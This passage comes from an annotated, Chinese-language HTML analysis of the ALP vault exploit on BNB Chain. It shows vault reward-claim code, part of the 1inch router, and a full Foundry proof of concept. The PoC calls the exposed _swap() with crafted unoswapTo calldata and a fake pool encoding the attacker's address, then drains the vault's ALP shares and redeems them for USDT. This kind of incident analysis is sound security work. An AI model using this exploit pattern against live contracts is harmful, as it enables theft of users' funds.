+<span class="source-line" id="snippet-5-L281"><span class="line-no">281</span>    if (userShares == 0) {</span>
+<span class="source-line" id="snippet-5-L282"><span class="line-no">282</span>      return;</span>
+<span class="source-line" id="snippet-5-L283"><span class="line-no">283</span>    }</span>
+<span class="source-line" id="snippet-5-L284"><span class="line-no">284</span>    for (</span>
+<span class="source-line" id="snippet-5-L285"><span class="line-no">285</span>      uint256 vaultIdx = 0;</span>
+<span class="source-line" id="snippet-5-L286"><span class="line-no">286</span>      vaultIdx &lt; totalClaimableRewards.length;</span>
+<span class="source-line" id="snippet-5-L287"><span class="line-no">287</span>      vaultIdx++</span>
+<span class="source-line" id="snippet-5-L288"><span class="line-no">288</span>    ) {</span>
+<span class="source-line" id="snippet-5-L289"><span class="line-no">289</span>      string memory protocolNameOfThisVault = totalClaimableRewards[vaultIdx]</span>
+<span class="source-line" id="snippet-5-L290"><span class="line-no">290</span>        .protocol;</span>
+<span class="source-line" id="snippet-5-L291"><span class="line-no">291</span>      bytes32 bytesOfvaultName = keccak256(bytes(protocolNameOfThisVault));</span>
+<span class="source-line" id="snippet-5-L292"><span class="line-no">292</span>      VaultClaimData memory valutClaimData;</span>
+<span class="source-line" id="snippet-5-L293"><span class="line-no">293</span>      if (bytesOfvaultName == keccak256(bytes(&quot;ApolloX-ALP&quot;))) {</span>
+<span class="source-line" id="snippet-5-L294"><span class="line-no">294</span>        valutClaimData = claimData.apolloXClaimData;</span>
+<span class="source-line" id="snippet-5-L295"><span class="line-no">295</span>      } else {</span>
+<span class="source-line" id="snippet-5-L296"><span class="line-no">296</span>        revert(</span>
+<span class="source-line" id="snippet-5-L297"><span class="line-no">297</span>          string(abi.encodePacked(&quot;Unknow Vault:&quot;, protocolNameOfThisVault))</span>
+<span class="source-line" id="snippet-5-L298"><span class="line-no">298</span>        );</span>
+<span class="source-line" id="snippet-5-L299"><span class="line-no">299</span>      }</span>
+<span class="source-line" id="snippet-5-L300"><span class="line-no">300</span>      // slither-disable-next-line calls-loop</span>
+<span class="source-line" id="snippet-5-L301"><span class="line-no">301</span>      _claimAllTheRewardsInThisVault(</span>
+<span class="source-line" id="snippet-5-L302"><span class="line-no">302</span>        vaultIdx,</span>
+<span class="source-line" id="snippet-5-L303"><span class="line-no">303</span>        totalClaimableRewards,</span>
+<span class="source-line" id="snippet-5-L304"><span class="line-no">304</span>        protocolNameOfThisVault,</span>
+<span class="source-line" id="snippet-5-L305"><span class="line-no">305</span>        valutClaimData,</span>
+<span class="source-line" id="snippet-5-L306"><span class="line-no">306</span>        useDump,</span>
+<span class="source-line" id="snippet-5-L307"><span class="line-no">307</span>        claimData.receiver</span>
+<span class="source-line" id="snippet-5-L308"><span class="line-no">308</span>      );</span>
+<span class="source-line" id="snippet-5-L309"><span class="line-no">309</span>    }</span>
+<span class="source-line" id="snippet-5-L310"><span class="line-no">310</span>  }</span>
+<aside data-record-type="snippet-note" data-from="278" data-to="None" data-contains="getClaimableRewards(payable(msg.sender))" data-legacy-json="{&quot;from&quot;:278,&quot;contains&quot;:&quot;getClaimableRewards(payable(msg.sender))&quot;,&quot;title&quot;:&quot;以当前调用者查询权益&quot;,&quot;text&quot;:&quot;正常领奖入口先查询调用者可领取的奖励。&quot;}"><a href="#snippet-5-L278">行 278–278</a> <strong>以当前调用者查询权益</strong><p>正常领奖入口先查询调用者可领取的奖励。</p></aside>
+<aside data-record-type="snippet-note" data-from="279" data-to="282" data-contains="uint256 userShares = balanceOf(msg.sender)" data-legacy-json="{&quot;from&quot;:279,&quot;contains&quot;:&quot;uint256 userShares = balanceOf(msg.sender)&quot;,&quot;title&quot;:&quot;检查调用者持有份额&quot;,&quot;text&quot;:&quot;无份额时返回；独立调用 _swap() 不会执行该判断。&quot;,&quot;to&quot;:282}"><a href="#snippet-5-L279">行 279–282</a> <strong>检查调用者持有份额</strong><p>无份额时返回；独立调用 _swap() 不会执行该判断。</p></aside>
+<aside data-record-type="snippet-note" data-from="301" data-to="308" data-contains="_claimAllTheRewardsInThisVault" data-legacy-json="{&quot;from&quot;:301,&quot;contains&quot;:&quot;_claimAllTheRewardsInThisVault&quot;,&quot;title&quot;:&quot;进入奖励处理流程&quot;,&quot;text&quot;:&quot;奖励领取经下游 claim、可选兑换及奖励记录更新完成。&quot;,&quot;to&quot;:308}"><a href="#snippet-5-L301">行 301–308</a> <strong>进入奖励处理流程</strong><p>奖励领取经下游 claim、可选兑换及奖励记录更新完成。</p></aside>
+</article>
+<article id="snippet-6" data-record-type="snippet" data-snippet-index="6" data-source-file="contracts/BasePortfolioV2.sol" data-start="468" data-end="528" data-legacy-json="{&quot;file&quot;:&quot;contracts/BasePortfolioV2.sol&quot;,&quot;contract&quot;:&quot;领奖子路径 · claim、兑换和记账&quot;,&quot;start&quot;:468,&quot;end&quot;:528,&quot;notes&quot;:[{&quot;from&quot;:476,&quot;contains&quot;:&quot;try vaults[vaultIdx].claim()&quot;,&quot;title&quot;:&quot;先从下游领取奖励&quot;,&quot;text&quot;:&quot;正常流程先取得下游奖励，再按奖励代币处理用户领取。&quot;},{&quot;from&quot;:486,&quot;contains&quot;:&quot;_returnRewardsInPreferredToken&quot;,&quot;title&quot;:&quot;进入可选奖励兑换&quot;,&quot;text&quot;:&quot;把奖励代币、接收者和 useDump 传给奖励交付辅助函数。&quot;,&quot;to&quot;:492},{&quot;from&quot;:493,&quot;contains&quot;:&quot;_resetUserRewardsOfInvestedProtocols&quot;,&quot;title&quot;:&quot;兑换与奖励记录更新配套&quot;,&quot;text&quot;:&quot;奖励处理完成后调用记录重置函数。直接 _swap() 不会进入这一流程。&quot;,&quot;to&quot;:497},{&quot;from&quot;:521,&quot;contains&quot;:&quot;_swap(rewardToken, valutClaimData.aggregatorData)&quot;,&quot;title&quot;:&quot;useDump 为 true 才兑换&quot;,&quot;text&quot;:&quot;兑换只是奖励领取的一个分支；useDump 为 false 时按用户奖励记录直接转账。&quot;}]}"><h3>contracts/BasePortfolioV2.sol:468-528</h3>
+<a href="../buggy/BasePortfolioV2.sol#L468">打开登记源码行 468–528</a>
+<span class="source-line" id="snippet-6-L468"><span class="line-no">468</span>  function _claimAllTheRewardsInThisVault(</span>
+<span class="source-line" id="snippet-6-L469"><span class="line-no">469</span>    uint256 vaultIdx,</span>
+<span class="source-line" id="snippet-6-L470"><span class="line-no">470</span>    ClaimableRewardOfAProtocol[] memory totalClaimableRewards,</span>
+<span class="source-line" id="snippet-6-L471"><span class="line-no">471</span>    string memory protocolNameOfThisVault,</span>
+<span class="source-line" id="snippet-6-L472"><span class="line-no">472</span>    VaultClaimData memory valutClaimData,</span>
+<span class="source-line" id="snippet-6-L473"><span class="line-no">473</span>    bool useDump,</span>
+<span class="source-line" id="snippet-6-L474"><span class="line-no">474</span>    address receiver</span>
+<span class="source-line" id="snippet-6-L475"><span class="line-no">475</span>  ) internal nonReentrant {</span>
+<span class="source-line" id="snippet-6-L476"><span class="line-no">476</span>    try vaults[vaultIdx].claim() {</span>
+<span class="source-line" id="snippet-6-L477"><span class="line-no">477</span>      for (</span>
+<span class="source-line" id="snippet-6-L478"><span class="line-no">478</span>        uint256 rewardIdxOfThisVault = 0;</span>
+<span class="source-line" id="snippet-6-L479"><span class="line-no">479</span>        rewardIdxOfThisVault &lt;</span>
+<span class="source-line" id="snippet-6-L480"><span class="line-no">480</span>        totalClaimableRewards[vaultIdx].claimableRewards.length;</span>
+<span class="source-line" id="snippet-6-L481"><span class="line-no">481</span>        rewardIdxOfThisVault++</span>
+<span class="source-line" id="snippet-6-L482"><span class="line-no">482</span>      ) {</span>
+<span class="source-line" id="snippet-6-L483"><span class="line-no">483</span>        address addressOfReward = totalClaimableRewards[vaultIdx]</span>
+<span class="source-line" id="snippet-6-L484"><span class="line-no">484</span>          .claimableRewards[rewardIdxOfThisVault]</span>
+<span class="source-line" id="snippet-6-L485"><span class="line-no">485</span>          .token;</span>
+<span class="source-line" id="snippet-6-L486"><span class="line-no">486</span>        _returnRewardsInPreferredToken(</span>
+<span class="source-line" id="snippet-6-L487"><span class="line-no">487</span>          addressOfReward,</span>
+<span class="source-line" id="snippet-6-L488"><span class="line-no">488</span>          valutClaimData,</span>
+<span class="source-line" id="snippet-6-L489"><span class="line-no">489</span>          protocolNameOfThisVault,</span>
+<span class="source-line" id="snippet-6-L490"><span class="line-no">490</span>          useDump,</span>
+<span class="source-line" id="snippet-6-L491"><span class="line-no">491</span>          receiver</span>
+<span class="source-line" id="snippet-6-L492"><span class="line-no">492</span>        );</span>
+<span class="source-line" id="snippet-6-L493"><span class="line-no">493</span>        _resetUserRewardsOfInvestedProtocols(</span>
+<span class="source-line" id="snippet-6-L494"><span class="line-no">494</span>          address(vaults[vaultIdx]),</span>
+<span class="source-line" id="snippet-6-L495"><span class="line-no">495</span>          protocolNameOfThisVault,</span>
+<span class="source-line" id="snippet-6-L496"><span class="line-no">496</span>          addressOfReward</span>
+<span class="source-line" id="snippet-6-L497"><span class="line-no">497</span>        );</span>
+<span class="source-line" id="snippet-6-L498"><span class="line-no">498</span>      }</span>
+<span class="source-line" id="snippet-6-L499"><span class="line-no">499</span>    } catch Error(string memory _errorMessage) {</span>
+<span class="source-line" id="snippet-6-L500"><span class="line-no">500</span>      emit ClaimError(_errorMessage);</span>
+<span class="source-line" id="snippet-6-L501"><span class="line-no">501</span>    }</span>
+<span class="source-line" id="snippet-6-L502"><span class="line-no">502</span>  }</span>
+<span class="source-line" id="snippet-6-L503"><span class="line-no">503</span></span>
+<span class="source-line" id="snippet-6-L504"><span class="line-no">504</span>  function _returnRewardsInPreferredToken(</span>
+<span class="source-line" id="snippet-6-L505"><span class="line-no">505</span>    address addressOfReward,</span>
+<span class="source-line" id="snippet-6-L506"><span class="line-no">506</span>    VaultClaimData memory valutClaimData,</span>
+<span class="source-line" id="snippet-6-L507"><span class="line-no">507</span>    string memory protocolNameOfThisVault,</span>
+<span class="source-line" id="snippet-6-L508"><span class="line-no">508</span>    bool useDump,</span>
+<span class="source-line" id="snippet-6-L509"><span class="line-no">509</span>    address receiver</span>
+<span class="source-line" id="snippet-6-L510"><span class="line-no">510</span>  ) internal {</span>
+<span class="source-line" id="snippet-6-L511"><span class="line-no">511</span>    IERC20 rewardToken = IERC20(addressOfReward);</span>
+<span class="source-line" id="snippet-6-L512"><span class="line-no">512</span>    if (useDump == false) {</span>
+<span class="source-line" id="snippet-6-L513"><span class="line-no">513</span>      SafeERC20.safeTransfer(</span>
+<span class="source-line" id="snippet-6-L514"><span class="line-no">514</span>        rewardToken,</span>
+<span class="source-line" id="snippet-6-L515"><span class="line-no">515</span>        receiver,</span>
+<span class="source-line" id="snippet-6-L516"><span class="line-no">516</span>        userRewardsOfInvestedProtocols[msg.sender][protocolNameOfThisVault][</span>
+<span class="source-line" id="snippet-6-L517"><span class="line-no">517</span>          addressOfReward</span>
+<span class="source-line" id="snippet-6-L518"><span class="line-no">518</span>        ]</span>
+<span class="source-line" id="snippet-6-L519"><span class="line-no">519</span>      );</span>
+<span class="source-line" id="snippet-6-L520"><span class="line-no">520</span>    } else {</span>
+<span class="source-line" id="snippet-6-L521"><span class="line-no">521</span>      uint256 swappedAmount = _swap(rewardToken, valutClaimData.aggregatorData);</span>
+<span class="source-line" id="snippet-6-L522"><span class="line-no">522</span>      SafeERC20.safeTransfer(</span>
+<span class="source-line" id="snippet-6-L523"><span class="line-no">523</span>        IERC20(valutClaimData.tokenOut),</span>
+<span class="source-line" id="snippet-6-L524"><span class="line-no">524</span>        receiver,</span>
+<span class="source-line" id="snippet-6-L525"><span class="line-no">525</span>        swappedAmount</span>
+<span class="source-line" id="snippet-6-L526"><span class="line-no">526</span>      );</span>
+<span class="source-line" id="snippet-6-L527"><span class="line-no">527</span>    }</span>
+<span class="source-line" id="snippet-6-L528"><span class="line-no">528</span>  }</span>
+<aside data-record-type="snippet-note" data-from="476" data-to="None" data-contains="try vaults[vaultIdx].claim()" data-legacy-json="{&quot;from&quot;:476,&quot;contains&quot;:&quot;try vaults[vaultIdx].claim()&quot;,&quot;title&quot;:&quot;先从下游领取奖励&quot;,&quot;text&quot;:&quot;正常流程先取得下游奖励，再按奖励代币处理用户领取。&quot;}"><a href="#snippet-6-L476">行 476–476</a> <strong>先从下游领取奖励</strong><p>正常流程先取得下游奖励，再按奖励代币处理用户领取。</p></aside>
+<aside data-record-type="snippet-note" data-from="486" data-to="492" data-contains="_returnRewardsInPreferredToken" data-legacy-json="{&quot;from&quot;:486,&quot;contains&quot;:&quot;_returnRewardsInPreferredToken&quot;,&quot;title&quot;:&quot;进入可选奖励兑换&quot;,&quot;text&quot;:&quot;把奖励代币、接收者和 useDump 传给奖励交付辅助函数。&quot;,&quot;to&quot;:492}"><a href="#snippet-6-L486">行 486–492</a> <strong>进入可选奖励兑换</strong><p>把奖励代币、接收者和 useDump 传给奖励交付辅助函数。</p></aside>
+<aside data-record-type="snippet-note" data-from="493" data-to="497" data-contains="_resetUserRewardsOfInvestedProtocols" data-legacy-json="{&quot;from&quot;:493,&quot;contains&quot;:&quot;_resetUserRewardsOfInvestedProtocols&quot;,&quot;title&quot;:&quot;兑换与奖励记录更新配套&quot;,&quot;text&quot;:&quot;奖励处理完成后调用记录重置函数。直接 _swap() 不会进入这一流程。&quot;,&quot;to&quot;:497}"><a href="#snippet-6-L493">行 493–497</a> <strong>兑换与奖励记录更新配套</strong><p>奖励处理完成后调用记录重置函数。直接 _swap() 不会进入这一流程。</p></aside>
+<aside data-record-type="snippet-note" data-from="521" data-to="None" data-contains="_swap(rewardToken, valutClaimData.aggregatorData)" data-legacy-json="{&quot;from&quot;:521,&quot;contains&quot;:&quot;_swap(rewardToken, valutClaimData.aggregatorData)&quot;,&quot;title&quot;:&quot;useDump 为 true 才兑换&quot;,&quot;text&quot;:&quot;兑换只是奖励领取的一个分支；useDump 为 false 时按用户奖励记录直接转账。&quot;}"><a href="#snippet-6-L521">行 521–521</a> <strong>useDump 为 true 才兑换</strong><p>兑换只是奖励领取的一个分支；useDump 为 false 时按用户奖励记录直接转账。</p></aside>
+</article>
+<article id="snippet-7" data-record-type="evidence-snippet" data-source-file="ALP_exp.sol" data-start="38" data-end="83" data-legacy-json="{&quot;file&quot;:&quot;ALP_exp.sol&quot;,&quot;contract&quot;:&quot;原始 PoC · 跳过业务入口直接调用 _swap&quot;,&quot;start&quot;:38,&quot;end&quot;:83,&quot;notes&quot;:[{&quot;from&quot;:41,&quot;contains&quot;:&quot;Vun(0xD188492217F09D18f2B0ecE3F8948015981e961a)&quot;,&quot;title&quot;:&quot;PoC 指向持有资金的代理&quot;,&quot;text&quot;:&quot;原始复现调用此金库代理；本条登记地址 0x1eabb7… 是其当前解析到的 StableCoinVault 实现。&quot;},{&quot;from&quot;:45,&quot;contains&quot;:&quot;36_727_073&quot;,&quot;title&quot;:&quot;原始复现的攻击前状态&quot;,&quot;text&quot;:&quot;公开 PoC 使用该 BSC 分叉区块，本轮仅阅读源码及已保存交易回执，未重跑。&quot;},{&quot;from&quot;:51,&quot;contains&quot;:&quot;ALP_APO.balanceOf(address(VUN))&quot;,&quot;title&quot;:&quot;目标是金库已有的份额资产&quot;,&quot;text&quot;:&quot;读取的是金库持有的 ALP_APO 余额，并未先通过金库存款或赎回入口取得操作这笔余额的依据。&quot;},{&quot;from&quot;:53,&quot;contains&quot;:&quot;pools[0] =&quot;,&quot;title&quot;:&quot;将攻击者伪装成交易池&quot;,&quot;text&quot;:&quot;编码池参数的低 160 位为攻击者测试合约地址，用来接收路由先行转出的输入代币。&quot;},{&quot;from&quot;:54,&quot;contains&quot;:&quot;VUN._swap(&quot;,&quot;title&quot;:&quot;直接调用公开子步骤&quot;,&quot;text&quot;:&quot;绕过 deposit()、redeem()、claim()，直接选择代币并构造传给 1inch 的调用数据。&quot;,&quot;to&quot;:64},{&quot;from&quot;:57,&quot;contains&quot;:&quot;unoswapTo(address,address,uint256,uint256,uint256[])&quot;,&quot;title&quot;:&quot;指令包含金额、接收者和假池&quot;,&quot;text&quot;:&quot;指定全部金库余额、攻击者接收者、最低兑换所得为零及伪造交易池。&quot;,&quot;to&quot;:62},{&quot;from&quot;:74,&quot;contains&quot;:&quot;ALP_APO.redeem(VUN_balance, r)&quot;,&quot;title&quot;:&quot;拿到份额后正常赎回&quot;,&quot;text&quot;:&quot;攻击者取得金库持有的 ALP_APO 份额后，将其赎回成 USDT；此处 redeem 的对象不是被绕过的上层金库。&quot;},{&quot;from&quot;:78,&quot;contains&quot;:&quot;function swap(&quot;,&quot;title&quot;:&quot;假池接口使外部调用完成&quot;,&quot;text&quot;:&quot;空的 swap() 与返回固定储备的 getReserves() 配合 minReturn = 0，让调用无需真实交付有价值的兑换所得即可完成。&quot;,&quot;to&quot;:82}],&quot;origin&quot;:&quot;site&quot;,&quot;path&quot;:&quot;content/supplemental-source/alp/ALP_exp.sol&quot;,&quot;provenance&quot;:&quot;public-reproduction&quot;,&quot;sourceUrl&quot;:&quot;https://github.com/SunWeb3Sec/DeFiHackLabs/blob/main/src/test/2024-03/ALP_exp.sol&quot;}"><h3>ALP_exp.sol:38-83</h3>
+<a href="assets/ALP_exp.sol#L38">打开登记源码行 38–83</a>
+<span class="source-line" id="snippet-7-L38"><span class="line-no">38</span>contract ContractTest is Test {</span>
+<span class="source-line" id="snippet-7-L39"><span class="line-no">39</span>    IERC20 constant USDT = Alp(0x55d398326f99059fF775485246999027B3197955);</span>
+<span class="source-line" id="snippet-7-L40"><span class="line-no">40</span>    Alp constant ALP_APO = Alp(0x9Ad45D46e2A2ca19BBB5D5a50Df319225aD60e0d);</span>
+<span class="source-line" id="snippet-7-L41"><span class="line-no">41</span>    Vun constant VUN = Vun(0xD188492217F09D18f2B0ecE3F8948015981e961a);</span>
+<span class="source-line" id="snippet-7-L42"><span class="line-no">42</span>    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);</span>
+<span class="source-line" id="snippet-7-L43"><span class="line-no">43</span></span>
+<span class="source-line" id="snippet-7-L44"><span class="line-no">44</span>    function setUp() external {</span>
+<span class="source-line" id="snippet-7-L45"><span class="line-no">45</span>        cheats.createSelectFork(&quot;bsc&quot;, 36_727_073);</span>
+<span class="source-line" id="snippet-7-L46"><span class="line-no">46</span>        deal(address(USDT), address(this), 0);</span>
+<span class="source-line" id="snippet-7-L47"><span class="line-no">47</span>    }</span>
+<span class="source-line" id="snippet-7-L48"><span class="line-no">48</span></span>
+<span class="source-line" id="snippet-7-L49"><span class="line-no">49</span>    function testExploit() external {</span>
+<span class="source-line" id="snippet-7-L50"><span class="line-no">50</span>        emit log_named_decimal_uint(&quot;[End] Attacker USDT before exploit&quot;, USDT.balanceOf(address(this)), 18);</span>
+<span class="source-line" id="snippet-7-L51"><span class="line-no">51</span>        uint256 VUN_balance = ALP_APO.balanceOf(address(VUN));</span>
+<span class="source-line" id="snippet-7-L52"><span class="line-no">52</span>        uint256[] memory pools = new uint256[](1);</span>
+<span class="source-line" id="snippet-7-L53"><span class="line-no">53</span>        pools[0] = uint256(1_457_847_883_966_391_224_294_152_661_087_436_089_985_854_139_374_837_306_518); // translate into hex,contain your address</span>
+<span class="source-line" id="snippet-7-L54"><span class="line-no">54</span>        VUN._swap(</span>
+<span class="source-line" id="snippet-7-L55"><span class="line-no">55</span>            address(ALP_APO),</span>
+<span class="source-line" id="snippet-7-L56"><span class="line-no">56</span>            abi.encodeWithSignature(</span>
+<span class="source-line" id="snippet-7-L57"><span class="line-no">57</span>                &quot;unoswapTo(address,address,uint256,uint256,uint256[])&quot;,</span>
+<span class="source-line" id="snippet-7-L58"><span class="line-no">58</span>                address(this),</span>
+<span class="source-line" id="snippet-7-L59"><span class="line-no">59</span>                address(ALP_APO),</span>
+<span class="source-line" id="snippet-7-L60"><span class="line-no">60</span>                VUN_balance,</span>
+<span class="source-line" id="snippet-7-L61"><span class="line-no">61</span>                0,</span>
+<span class="source-line" id="snippet-7-L62"><span class="line-no">62</span>                pools</span>
+<span class="source-line" id="snippet-7-L63"><span class="line-no">63</span>            )</span>
+<span class="source-line" id="snippet-7-L64"><span class="line-no">64</span>        );</span>
+<span class="source-line" id="snippet-7-L65"><span class="line-no">65</span>        ALP_APO.maxRedeem(address(this));</span>
+<span class="source-line" id="snippet-7-L66"><span class="line-no">66</span>        ALP_APO.approve(address(ALP_APO), VUN_balance);</span>
+<span class="source-line" id="snippet-7-L67"><span class="line-no">67</span>        RedeemData memory r;</span>
+<span class="source-line" id="snippet-7-L68"><span class="line-no">68</span>        r.amount = VUN_balance;</span>
+<span class="source-line" id="snippet-7-L69"><span class="line-no">69</span>        r.receiver = address(this);</span>
+<span class="source-line" id="snippet-7-L70"><span class="line-no">70</span>        r.apolloXRedeemData.alpTokenOut = address(USDT);</span>
+<span class="source-line" id="snippet-7-L71"><span class="line-no">71</span>        r.apolloXRedeemData.minOut = 0;</span>
+<span class="source-line" id="snippet-7-L72"><span class="line-no">72</span>        r.apolloXRedeemData.tokenOut = address(USDT);</span>
+<span class="source-line" id="snippet-7-L73"><span class="line-no">73</span>        r.apolloXRedeemData.aggregatorData = &quot;&quot;;</span>
+<span class="source-line" id="snippet-7-L74"><span class="line-no">74</span>        ALP_APO.redeem(VUN_balance, r);</span>
+<span class="source-line" id="snippet-7-L75"><span class="line-no">75</span>        emit log_named_decimal_uint(&quot;[End] Attacker USDT balance after exploit&quot;, USDT.balanceOf(address(this)), 18);</span>
+<span class="source-line" id="snippet-7-L76"><span class="line-no">76</span>    }</span>
+<span class="source-line" id="snippet-7-L77"><span class="line-no">77</span></span>
+<span class="source-line" id="snippet-7-L78"><span class="line-no">78</span>    function swap(uint256 a, uint256 b, address c, bytes memory d) external {}</span>
+<span class="source-line" id="snippet-7-L79"><span class="line-no">79</span></span>
+<span class="source-line" id="snippet-7-L80"><span class="line-no">80</span>    function getReserves() public view returns (uint256, uint256, uint256) {</span>
+<span class="source-line" id="snippet-7-L81"><span class="line-no">81</span>        return (1, 1, block.timestamp);</span>
+<span class="source-line" id="snippet-7-L82"><span class="line-no">82</span>    }</span>
+<span class="source-line" id="snippet-7-L83"><span class="line-no">83</span>}</span>
+<aside data-record-type="snippet-note" data-from="41" data-to="None" data-contains="Vun(0xD188492217F09D18f2B0ecE3F8948015981e961a)" data-legacy-json="{&quot;from&quot;:41,&quot;contains&quot;:&quot;Vun(0xD188492217F09D18f2B0ecE3F8948015981e961a)&quot;,&quot;title&quot;:&quot;PoC 指向持有资金的代理&quot;,&quot;text&quot;:&quot;原始复现调用此金库代理；本条登记地址 0x1eabb7… 是其当前解析到的 StableCoinVault 实现。&quot;}"><a href="#snippet-7-L41">行 41–41</a> <strong>PoC 指向持有资金的代理</strong><p>原始复现调用此金库代理；本条登记地址 0x1eabb7… 是其当前解析到的 StableCoinVault 实现。</p></aside>
+<aside data-record-type="snippet-note" data-from="45" data-to="None" data-contains="36_727_073" data-legacy-json="{&quot;from&quot;:45,&quot;contains&quot;:&quot;36_727_073&quot;,&quot;title&quot;:&quot;原始复现的攻击前状态&quot;,&quot;text&quot;:&quot;公开 PoC 使用该 BSC 分叉区块，本轮仅阅读源码及已保存交易回执，未重跑。&quot;}"><a href="#snippet-7-L45">行 45–45</a> <strong>原始复现的攻击前状态</strong><p>公开 PoC 使用该 BSC 分叉区块，本轮仅阅读源码及已保存交易回执，未重跑。</p></aside>
+<aside data-record-type="snippet-note" data-from="51" data-to="None" data-contains="ALP_APO.balanceOf(address(VUN))" data-legacy-json="{&quot;from&quot;:51,&quot;contains&quot;:&quot;ALP_APO.balanceOf(address(VUN))&quot;,&quot;title&quot;:&quot;目标是金库已有的份额资产&quot;,&quot;text&quot;:&quot;读取的是金库持有的 ALP_APO 余额，并未先通过金库存款或赎回入口取得操作这笔余额的依据。&quot;}"><a href="#snippet-7-L51">行 51–51</a> <strong>目标是金库已有的份额资产</strong><p>读取的是金库持有的 ALP_APO 余额，并未先通过金库存款或赎回入口取得操作这笔余额的依据。</p></aside>
+<aside data-record-type="snippet-note" data-from="53" data-to="None" data-contains="pools[0] =" data-legacy-json="{&quot;from&quot;:53,&quot;contains&quot;:&quot;pools[0] =&quot;,&quot;title&quot;:&quot;将攻击者伪装成交易池&quot;,&quot;text&quot;:&quot;编码池参数的低 160 位为攻击者测试合约地址，用来接收路由先行转出的输入代币。&quot;}"><a href="#snippet-7-L53">行 53–53</a> <strong>将攻击者伪装成交易池</strong><p>编码池参数的低 160 位为攻击者测试合约地址，用来接收路由先行转出的输入代币。</p></aside>
+<aside data-record-type="snippet-note" data-from="54" data-to="64" data-contains="VUN._swap(" data-legacy-json="{&quot;from&quot;:54,&quot;contains&quot;:&quot;VUN._swap(&quot;,&quot;title&quot;:&quot;直接调用公开子步骤&quot;,&quot;text&quot;:&quot;绕过 deposit()、redeem()、claim()，直接选择代币并构造传给 1inch 的调用数据。&quot;,&quot;to&quot;:64}"><a href="#snippet-7-L54">行 54–64</a> <strong>直接调用公开子步骤</strong><p>绕过 deposit()、redeem()、claim()，直接选择代币并构造传给 1inch 的调用数据。</p></aside>
+<aside data-record-type="snippet-note" data-from="57" data-to="62" data-contains="unoswapTo(address,address,uint256,uint256,uint256[])" data-legacy-json="{&quot;from&quot;:57,&quot;contains&quot;:&quot;unoswapTo(address,address,uint256,uint256,uint256[])&quot;,&quot;title&quot;:&quot;指令包含金额、接收者和假池&quot;,&quot;text&quot;:&quot;指定全部金库余额、攻击者接收者、最低兑换所得为零及伪造交易池。&quot;,&quot;to&quot;:62}"><a href="#snippet-7-L57">行 57–62</a> <strong>指令包含金额、接收者和假池</strong><p>指定全部金库余额、攻击者接收者、最低兑换所得为零及伪造交易池。</p></aside>
+<aside data-record-type="snippet-note" data-from="74" data-to="None" data-contains="ALP_APO.redeem(VUN_balance, r)" data-legacy-json="{&quot;from&quot;:74,&quot;contains&quot;:&quot;ALP_APO.redeem(VUN_balance, r)&quot;,&quot;title&quot;:&quot;拿到份额后正常赎回&quot;,&quot;text&quot;:&quot;攻击者取得金库持有的 ALP_APO 份额后，将其赎回成 USDT；此处 redeem 的对象不是被绕过的上层金库。&quot;}"><a href="#snippet-7-L74">行 74–74</a> <strong>拿到份额后正常赎回</strong><p>攻击者取得金库持有的 ALP_APO 份额后，将其赎回成 USDT；此处 redeem 的对象不是被绕过的上层金库。</p></aside>
+<aside data-record-type="snippet-note" data-from="78" data-to="82" data-contains="function swap(" data-legacy-json="{&quot;from&quot;:78,&quot;contains&quot;:&quot;function swap(&quot;,&quot;title&quot;:&quot;假池接口使外部调用完成&quot;,&quot;text&quot;:&quot;空的 swap() 与返回固定储备的 getReserves() 配合 minReturn = 0，让调用无需真实交付有价值的兑换所得即可完成。&quot;,&quot;to&quot;:82}"><a href="#snippet-7-L78">行 78–82</a> <strong>假池接口使外部调用完成</strong><p>空的 swap() 与返回固定储备的 getReserves() 配合 minReturn = 0，让调用无需真实交付有价值的兑换所得即可完成。</p></aside>
+</article>
+<article id="snippet-8" data-record-type="snippet" data-snippet-index="7" data-source-file="AggregationRouterV5.sol" data-start="2888" data-end="2900" data-legacy-json="{&quot;file&quot;:&quot;AggregationRouterV5.sol&quot;,&quot;contract&quot;:&quot;1inch · 从当前调用者向第一个交易池扣款&quot;,&quot;start&quot;:2888,&quot;end&quot;:2900,&quot;notes&quot;:[{&quot;from&quot;:2895,&quot;contains&quot;:&quot;caller()&quot;,&quot;title&quot;:&quot;路由看到的调用者是金库&quot;,&quot;text&quot;:&quot;金库通过 call 发起 unoswapTo()，此处 caller() 取金库地址，成为 transferFrom 的资金来源。&quot;},{&quot;from&quot;:2896,&quot;contains&quot;:&quot;and(rawPair, _ADDRESS_MASK)&quot;,&quot;title&quot;:&quot;接收者来自第一个池参数&quot;,&quot;text&quot;:&quot;池地址从外部调用数据解析；PoC 把它设置为攻击者合约。&quot;},{&quot;from&quot;:2899,&quot;contains&quot;:&quot;call(gas(), srcToken&quot;,&quot;title&quot;:&quot;使用正常 allowance 执行扣款&quot;,&quot;text&quot;:&quot;路由调用代币 transferFrom(金库, 第一个池, amount)，消费金库刚刚给路由建立的授权。&quot;}],&quot;origin&quot;:&quot;site&quot;,&quot;path&quot;:&quot;content/supplemental-source/alp/AggregationRouterV5.sol&quot;,&quot;provenance&quot;:&quot;verified-contract&quot;,&quot;sourceUrl&quot;:&quot;https://sourcify.dev/server/v2/contract/56/0x1111111254eeb25477b68fb85ed929f73a960582?fields=all&quot;}"><h3>AggregationRouterV5.sol:2888-2900</h3>
+<a href="../buggy/AggregationRouterV5.sol#L2888">打开登记源码行 2888–2900</a>
+<span class="source-line" id="snippet-8-L2888"><span class="line-no">2888</span>            default {</span>
+<span class="source-line" id="snippet-8-L2889"><span class="line-no">2889</span>                if callvalue() {</span>
+<span class="source-line" id="snippet-8-L2890"><span class="line-no">2890</span>                    mstore(0, 0x1841b4e100000000000000000000000000000000000000000000000000000000)  // InvalidMsgValue()</span>
+<span class="source-line" id="snippet-8-L2891"><span class="line-no">2891</span>                    revert(0, 4)</span>
+<span class="source-line" id="snippet-8-L2892"><span class="line-no">2892</span>                }</span>
+<span class="source-line" id="snippet-8-L2893"><span class="line-no">2893</span></span>
+<span class="source-line" id="snippet-8-L2894"><span class="line-no">2894</span>                mstore(emptyPtr, _TRANSFER_FROM_CALL_SELECTOR)</span>
+<span class="source-line" id="snippet-8-L2895"><span class="line-no">2895</span>                mstore(add(emptyPtr, 0x4), caller())</span>
+<span class="source-line" id="snippet-8-L2896"><span class="line-no">2896</span>                mstore(add(emptyPtr, 0x24), and(rawPair, _ADDRESS_MASK))</span>
+<span class="source-line" id="snippet-8-L2897"><span class="line-no">2897</span>                mstore(add(emptyPtr, 0x44), amount)</span>
